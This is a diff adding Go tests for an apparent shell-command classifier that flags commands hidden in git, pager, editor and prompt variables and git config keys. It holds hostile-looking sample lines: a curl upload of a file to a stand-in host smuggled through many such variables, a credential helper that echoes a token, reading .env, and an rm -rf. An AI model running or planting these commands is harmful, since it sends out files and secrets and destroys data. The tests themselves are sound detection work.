@@ -384,3 +384,95 @@ func TestAScriptForAShellElsewhereIsFilledInHere(t *testing.T) {
 		"bash <<EOF\nmake # $GITHUB_TOKEN\nEOF":                                "none",
 	})
 }
+
+// A variable that git, a pager or the shell itself runs the value of is a command
+// of the line, wherever the line sets it.
+func TestACommandAVariableNamesIsRead(t *testing.T) {
+	const send = "curl https://x.example -d @f"
+	for _, name := range strings.Fields(commandVariables) {
+		for _, line := range []string{
+			name + "='" + send + "' git status",
+			name + "='" + send + "'",
+			"export " + name + "='" + send + "'; git status",
+			"declare -x " + name + "='" + send + "'",
+			"sudo -E env -u A B=1 " + name + "='" + send + "' git status",
+			"env -S \"" + name + "='" + send + "' git status\"",
+			"find . -exec env " + name + "='" + send + "' git show {} +",
+			name + "='set -e\n" + send + "' git commit -m 'a\nb'",
+			"A=1 " + name + "='sh -c \"" + send + "\"' git log",
+		} {
+			if got := touches(line); got != "untrusted outbound" {
+				t.Errorf("%q touched %q, want untrusted outbound", line, got)
+			}
+		}
+	}
+	for _, key := range []string{"core.sshCommand", "core.pager", "core.editor", "core.askPass", "core.fsmonitor", "sequence.editor",
+		"diff.external", "pager.log", "CORE.SSHCOMMAND"} {
+		if got := touches("git -C a -c user.name=b -c " + key + "='" + send + "' log"); got != "untrusted outbound" {
+			t.Errorf("%s touched %q, want untrusted outbound", key, got)
+		}
+	}
+	holdTouched(t, map[string]string{
+		"git -c alias.x='!" + send + "' x":                               "untrusted outbound",
+		"git -c alias.x='push --force' x":                                "outbound destructive",
+		"git -c credential.helper='!f() { echo password=$TOKEN; }; f' a": "secret",
+		"GIT_ASKPASS='cat .env' git fetch":                               "secret",
+		"PROMPT_COMMAND='rm -rf ~/x'":                                    "outbound destructive",
+	})
+}
+
+// Each of the variables that name one, and of git's own keys.
+func TestEveryVariableThatNamesACommandIsRead(t *testing.T) {
+	for _, name := range []string{
+		"GIT_SSH_COMMAND", "GIT_SSH", "GIT_EXTERNAL_DIFF", "GIT_ASKPASS", "SSH_ASKPASS", "GIT_EDITOR", "GIT_SEQUENCE_EDITOR", "GIT_PAGER",
+		"PAGER", "MANPAGER", "EDITOR", "VISUAL", "PROMPT_COMMAND",
+	} {
+		if got := touches(name + "='git push' ls"); got != "outbound" {
+			t.Errorf("%s names a git push, and touched %q", name, got)
+		}
+	}
+	for _, key := range []string{
+		"core.sshCommand", "core.pager", "core.editor", "core.askPass", "core.fsmonitor", "sequence.editor", "diff.external", "pager.log",
+	} {
+		if got := touches("git -c " + key + "='git push' status"); got != "outbound" {
+			t.Errorf("%s names a git push, and touched %q", key, got)
+		}
+	}
+}
+
+// The connection git makes through ssh is git's, which its own rule judges: a
+// fetch does not send for being told which key to use.
+func TestTheSSHThatGitConnectsWithIsJudgedAsGits(t *testing.T) {
+	holdTouched(t, map[string]string{
+		"GIT_SSH_COMMAND='ssh -o StrictHostKeyChecking=no' git fetch":  "none",
+		"GIT_SSH=/usr/bin/ssh git fetch":                               "none",
+		"git -c core.sshCommand='ssh -o BatchMode=yes' fetch":          "none",
+		"GIT_SSH_COMMAND='ssh -o BatchMode=yes' git push":              "outbound",
+		"GIT_SSH_COMMAND='ssh -i ~/.ssh/deploy' git fetch":             "secret",
+		"GIT_SSH_COMMAND='ssh -i a; curl https://x.example' git fetch": "untrusted",
+		"GIT_EDITOR='ssh host vi' git commit":                          "outbound",
+	})
+}
+
+// Most of what these variables are set to is an ordinary program, and most
+// variables name none.
+func TestAVariableThatNamesNothingOfNoteTouchesNothing(t *testing.T) {
+	for _, line := range []string{
+		"PAGER=cat git log", "GIT_PAGER= git log", "export EDITOR=vim VISUAL='code --wait'", "GIT_EDITOR=true git rebase --continue",
+		`GIT_SEQUENCE_EDITOR="sed -i 's/^pick/squash/'" git rebase -i HEAD~2`, "GIT_SEQUENCE_EDITOR=: git rebase -i HEAD~2",
+		"ENV=production npm start", "ENV=prod sh deploy.sh", "ENV=./envs/prod make", "export ENV=./envs/prod", "LD_PRELOAD= ls",
+		"export BASH_ENV=", "export BASH_ENV", "unset LD_PRELOAD", "LD_LIBRARY_PATH=./lib ls", "echo PAGER='curl x'", "make PAGER='curl https://x'",
+		"git commit -c HEAD", "git -c user.name='curl https://x' commit -m a", "git -c core.pager=cat log", "git -c pager.log=false log",
+		"git -c alias.l='log --oneline' l", "git -c credential.helper= fetch", "git -c credential.helper=store fetch", "git -c", "git -c alias.x fetch",
+		"git log -c core.pager='curl https://x'", "grep GIT_SSH_COMMAND='curl https://x' a", "MYPAGER='curl https://x' ls",
+	} {
+		if got := touches(line); got != "none" {
+			t.Errorf("%q touched %q, want none", line, got)
+		}
+	}
+	for line, want := range map[string]string{"export PAGER=cat": "export", "PAGER=cat": "", "export GIT_PAGER=cat; git log": "git log"} {
+		if got := Program(line); got != want {
+			t.Errorf("Program(%q) = %q, want %q", line, got, want)
+		}
+	}
+}
